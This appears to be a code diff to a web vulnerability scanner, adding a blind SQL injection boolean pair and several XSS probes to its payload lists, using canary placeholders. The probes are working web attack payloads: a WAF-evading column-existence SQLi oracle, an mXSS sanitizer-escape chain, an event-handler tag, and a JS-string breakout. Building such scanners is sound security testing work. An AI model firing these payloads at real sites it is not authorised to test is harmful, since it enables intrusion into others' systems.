@@ -36,6 +36,11 @@ const BOOLEAN_PAIRS = [
   // 1e1=1 is FALSE; slips past WAFs that only signature-block digit
   // tautologies like 1=1.
   ["' AND 1e0=1-- -", "' AND 1e1=1-- -"],
+  // community 2026-11-23: column-existence blind oracle (mll.sh,
+  // "bypassing WAF rate limiting to prove blind sqli", Apr 2026) — a real
+  // column name keeps the query valid (baseline page), a nonsense column
+  // errors out. Slips past WAFs that signature-block 1=1 tautologies.
+  ["' AND id='1", "' AND aegis_nosuchcol='1"],
 ];
 
 // canary-based UNION confirmation: {cols, build(canary)}
@@ -221,9 +226,27 @@ const XSS_PROBES = [
   // content-visibility is auto (PortSwigger XSS cheat sheet, "event handlers
   // that do not require user interaction" section).
   { name: "html-contentvisibility", t: "<xss oncontentvisibilityautostatechange={C} style=display:block;content-visibility:auto>", kinds: ["tag"] },
+  // --- community additions 2026-11-23 (web-indexed writeup roundup) ---
+  // "Context-switching machine gun" mXSS: 17-element parser-state chain
+  // (table foster-parenting -> MathML integration point -> nested table ->
+  // SVG foreignObject -> formatting-element stack) that re-parents the
+  // trailing <script> out of sanitized containment (frankhacks, Sep 2026).
+  // Distinct chain + script sink vs the existing html-math-nest probe.
+  { name: "mxss-machinegun", t: '<table><tr><td><math><mtext><table><mglyph><style><svg><foreignObject><div xmlns="http://www.w3.org/1999/xhtml"><p><b><p><button><p><script>{C}</script>', kinds: ["tag"] },
+  // <video onloadstart>: media load-start event fires with no user
+  // interaction when the fetch begins, even for a bad src (2026 XSS
+  // cheatsheet roundup, srl.exp.net "2025-2026 payload additions").
+  { name: "html-video-onloadstart", t: "<video onloadstart={C} src=x></video>", kinds: ["tag"] },
+  // ES6 module import: executes JS without a classic <script src> — the
+  // data: URL carries the canary (2026 XSS cheatsheet roundup).
+  { name: "html-script-module", t: `<script type="module">import('data:text/javascript,{C}')</script>`, kinds: ["tag"] },
+  // Minus-operator JS-string breakout: '-{C}-' escapes a single-quoted JS
+  // string with no semicolon, plus, or angle brackets — bypasses filters
+  // that block ; + % " < > (Root-Me DOM-XSS writeup, Nov 18 2026).
+  { name: "js-minus", t: "'-{C}-'", kinds: ["js"] },
 ];
 
-const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 40 };
+const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 44 };
 
 /* ------------------------------------------------------------------ */
 /* SSTI — distinctive-math probes (detection only)                     */
